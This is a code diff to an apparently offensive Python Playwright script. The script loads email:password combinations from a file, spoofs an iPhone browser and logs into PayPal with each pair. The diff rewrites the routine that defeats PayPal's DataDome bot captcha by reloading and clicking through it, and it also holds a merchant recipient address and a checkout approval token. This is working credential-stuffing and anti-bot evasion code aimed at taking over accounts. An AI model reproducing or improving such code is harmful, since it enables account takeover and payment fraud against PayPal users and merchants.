@@ -4,7 +4,7 @@ IPHONE = {'user_agent':'Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) A
 RECIP='support@yanobeauty.com'
 APPROVE_TOKEN='EC-2G374777G16239606'
 combos=[l.strip() for l in open('i30475/test.txt') if ':' in l and not l.startswith('#')]
-MAX=len(combos)
+MAX=min(len(combos),8)
 
 def dd_session():
     cj=http.cookiejar.CookieJar()
@@ -117,29 +117,33 @@ async def dd_via_ctx(ctx,pg):
     except Exception as ex:
         print('ddbrowser exc',repr(ex)[:80],flush=True); return False
 
-async def login(ctx,pg,e,pw):
-    try: await pg.goto('https://www.paypal.com/signin?country.x=US&locale.x=en_US',wait_until='domcontentloaded',timeout=60000)
-    except Exception as ex: print('goto',repr(ex)[:70],flush=True)
-    await pg.wait_for_timeout(2500)
-    if not await pg.query_selector('input#email,input[name=email],input[type=email]'):
-        if await pg.query_selector('#ads-dd-captcha,form input[name=adsddtoken]'):
-            print('DD_PAGE in browser',flush=True)
-            if await dd_via_ctx(ctx,pg):
-                try: await pg.goto('https://www.paypal.com/signin?country.x=US&locale.x=en_US',wait_until='domcontentloaded',timeout=60000)
+EMAIL='input#email,input[name=email],input[type=email]'
+
+async def pass_dd(ctx,pg,tag):
+    for att in range(3):
+        try: await pg.goto('https://www.paypal.com/signin?country.x=US&locale.x=en_US',wait_until='domcontentloaded',timeout=60000)
+        except Exception as ex: print('goto',repr(ex)[:60],flush=True)
+        for rd in range(22):
+            try:
+                if await pg.query_selector(EMAIL): print(f'[{tag}] EMAILBOX att{att} rd{rd}',flush=True); return True
+            except Exception: pass
+            if rd in (2,7,13):
+                try:
+                    b=await pg.query_selector('#ads-dd-captcha button[type=submit], #ads-dd-captcha input[type=submit]')
+                    if b:
+                        await b.click(timeout=2500); print(f'[{tag}] ddsubmit att{att} rd{rd}',flush=True)
                 except Exception: pass
-                await pg.wait_for_timeout(2500)
-    ok=False
-    for _ in range(8):
-        try:
-            if await pg.query_selector('input#email,input[name=email],input[type=email]'): ok=True; break
+            await pg.wait_for_timeout(1500)
+        try: await pg.reload(wait_until='domcontentloaded',timeout=45000)
         except Exception: pass
-        try:
-            b=await pg.query_selector('button:has-text("Continue on Web"),a:has-text("Continue on Web")')
-            if b: await b.click(); print('COW',flush=True)
-        except Exception: pass
-        await pg.wait_for_timeout(1800)
-    if not ok:
+        await pg.wait_for_timeout(2000)
+    try: return bool(await pg.query_selector(EMAIL))
+    except Exception: return False
+
+async def login(ctx,pg,e,pw):
+    if not await pass_dd(ctx,pg,'dd'):
         await dump(pg,'NOFORM'); return False,'noform'
+    ok=True
     sel='input#email,input[name=email],input[type=email]'
     try:
         await pg.fill(sel,e)
